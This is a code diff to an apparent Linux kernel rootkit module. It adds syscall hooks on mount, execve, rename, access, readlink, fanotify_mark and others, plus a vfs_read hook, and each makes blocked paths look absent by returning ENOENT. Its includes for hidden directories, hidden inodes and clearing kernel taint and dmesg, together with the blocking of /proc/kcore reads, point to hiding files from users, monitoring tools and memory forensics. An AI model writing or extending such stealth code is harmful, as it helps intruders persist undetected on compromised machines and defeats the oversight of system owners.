@@ -6,6 +6,7 @@
 #include "../include/nch_str.h"
 #include "../include/hiding_directory_def.h"
 #include "../include/hidden_inodes.h"
+#include "../include/clear_taint_dmesg.h"
 
 #define PATH_BUF_SIZE 256
 
@@ -1525,7 +1526,7 @@ static notrace int hook_creat_arg1(struct pt_regs *regs)
  * sleeps (__getname, user_path_at) and BUGged the kernel when called from a
  * kprobe pre_handler (measured: fs/buffer.c BUG via __find_get_block). */
 static DEFINE_PER_CPU(char[NCH_OPEN_BUF], nch_k_pcpu_buf);
-static notrace bool nch_k_path_blocked(const char __user *upath)
+notrace bool nch_k_path_blocked(const char __user *upath)
 {
     char *buf;
     long copied;
@@ -1601,6 +1602,77 @@ static notrace int kpf_inotify_add_watch(struct pt_regs *regs)
 }
 static int (*kp_name_to_handle_at)(struct pt_regs *);
 static notrace int kpf_name_to_handle_at(struct pt_regs *regs)
+{
+    return nch_k_path_blocked((const char __user *)regs->si) ? -ENOENT : 0;
+}
+static int (*kp_fanotify_mark)(struct pt_regs *);
+static notrace int kpf_fanotify_mark(struct pt_regs *regs)
+{
+    /* fanotify_mark(dfd, flags, mask, fd, path) on 4.4: path is arg5 (r8). */
+    return nch_k_path_blocked((const char __user *)regs->r8) ? -ENOENT : 0;
+}
+static int (*kp_mount)(struct pt_regs *);
+static notrace int kpf_mount(struct pt_regs *regs)
+{
+    /* mount(source, target, fstype, flags, data): target is arg2 (si). */
+    return nch_k_path_blocked((const char __user *)regs->si) ? -ENOENT : 0;
+}
+/* Read-side whole-file-secret gate for <4.17 (no ftable read hooks there).
+ * /proc/kcore and /proc/vmallocinfo can be reached through any number of
+ * path aliases (/tmp/x -> /proc/kcore, /tmp/../proc/kcore), which the
+ * path-string open hooks cannot all canonicalise inside INT3. vfs_read has
+ * the opened struct file, so decide on its dentry + mount (is_blocked_proc_
+ * file also verifies the mount is procfs, so an innocent /tmp/kcore passes). */
+static int (*kp_vfs_read)(struct pt_regs *);
+static notrace int kpf_vfs_read(struct pt_regs *regs)
+{
+    struct file *file = (struct file *)regs->di;
+    return is_blocked_proc_file(file) ? -ENOENT : 0;
+}
+/* Remaining ia32 dispatch entries on 4.4: the 32-bit table calls the same
+ * sys_* wrapper as x64 (verified from arch/x86/entry/syscall_32.tbl in the
+ * 4.4 headers), so one kprobe per wrapper covers both ABIs. */
+NCH_K_DENY1(rename, di)
+NCH_K_DENY1(execve, di)
+NCH_K_DENY1(umount, di)
+NCH_K_DENY1(oldumount, di)
+NCH_K_DENY1(pivot_root, di)
+NCH_K_DENY1(swapon, di)
+NCH_K_DENY1(quotactl, di)
+NCH_K_DENY1(chown16, di)
+NCH_K_DENY1(lchown16, di)
+NCH_K_DENY1(truncate, di)
+NCH_K_DENY1(access, di)
+NCH_K_DENY1(readlink, di)
+static int (*kp_renameat)(struct pt_regs *);
+static notrace int kpf_renameat(struct pt_regs *regs)
+{
+    return (nch_k_path_blocked((const char __user *)regs->si) ||
+            nch_k_path_blocked((const char __user *)regs->r10)) ? -ENOENT : 0;
+}
+static int (*kp_renameat2)(struct pt_regs *);
+static notrace int kpf_renameat2(struct pt_regs *regs)
+{
+    return (nch_k_path_blocked((const char __user *)regs->si) ||
+            nch_k_path_blocked((const char __user *)regs->r10)) ? -ENOENT : 0;
+}
+static int (*kp_symlinkat)(struct pt_regs *);
+static notrace int kpf_symlinkat(struct pt_regs *regs)
+{
+    return nch_k_path_blocked((const char __user *)regs->dx) ? -ENOENT : 0;
+}
+static int (*kp_faccessat)(struct pt_regs *);
+static notrace int kpf_faccessat(struct pt_regs *regs)
+{
+    return nch_k_path_blocked((const char __user *)regs->si) ? -ENOENT : 0;
+}
+static int (*kp_readlinkat)(struct pt_regs *);
+static notrace int kpf_readlinkat(struct pt_regs *regs)
+{
+    return nch_k_path_blocked((const char __user *)regs->si) ? -ENOENT : 0;
+}
+static int (*kp_execveat)(struct pt_regs *);
+static notrace int kpf_execveat(struct pt_regs *regs)
 {
     return nch_k_path_blocked((const char __user *)regs->si) ? -ENOENT : 0;
 }
@@ -1688,6 +1760,30 @@ static struct ftrace_hook hooks[] = {
     HOOK("sys_lremovexattr",    kpf_lremovexattr,    &kp_lremovexattr),
     HOOK("sys_inotify_add_watch", kpf_inotify_add_watch, &kp_inotify_add_watch),
     HOOK("sys_name_to_handle_at", kpf_name_to_handle_at, &kp_name_to_handle_at),
+    HOOK("sys_fanotify_mark",   kpf_fanotify_mark,   &kp_fanotify_mark),
+    HOOK("sys_mount",           kpf_mount,           &kp_mount),
+    HOOK("vfs_read",            kpf_vfs_read,        &kp_vfs_read),
+    HOOK("sys_unlink",          kpf_unlink,          &kp_unlink),
+    HOOK("sys_unlinkat",        kpf_unlinkat,        &kp_unlinkat),
+    HOOK("sys_rename",          kpf_rename,          &kp_rename),
+    HOOK("sys_renameat",        kpf_renameat,        &kp_renameat),
+    HOOK("sys_renameat2",       kpf_renameat2,       &kp_renameat2),
+    HOOK("sys_linkat",          kpf_linkat,          &kp_linkat),
+    HOOK("sys_symlinkat",       kpf_symlinkat,       &kp_symlinkat),
+    HOOK("sys_truncate",        kpf_truncate,        &kp_truncate),
+    HOOK("sys_access",          kpf_access,          &kp_access),
+    HOOK("sys_faccessat",       kpf_faccessat,       &kp_faccessat),
+    HOOK("sys_readlink",        kpf_readlink,        &kp_readlink),
+    HOOK("sys_readlinkat",      kpf_readlinkat,      &kp_readlinkat),
+    HOOK("sys_execve",          kpf_execve,          &kp_execve),
+    HOOK("sys_execveat",        kpf_execveat,        &kp_execveat),
+    HOOK("sys_umount",          kpf_umount,          &kp_umount),
+    HOOK("sys_oldumount",       kpf_oldumount,       &kp_oldumount),
+    HOOK("sys_pivot_root",      kpf_pivot_root,      &kp_pivot_root),
+    HOOK("sys_swapon",          kpf_swapon,          &kp_swapon),
+    HOOK("sys_quotactl",        kpf_quotactl,        &kp_quotactl),
+    HOOK("sys_chown16",         kpf_chown16,         &kp_chown16),
+    HOOK("sys_lchown16",        kpf_lchown16,        &kp_lchown16),
     HOOK("sys_mkdir",           kpf_mkdir,           &kp_mkdir),
     HOOK("sys_mkdirat",         kpf_mkdirat,         &kp_mkdirat),
     HOOK("sys_mknod",           kpf_mknod,           &kp_mknod),
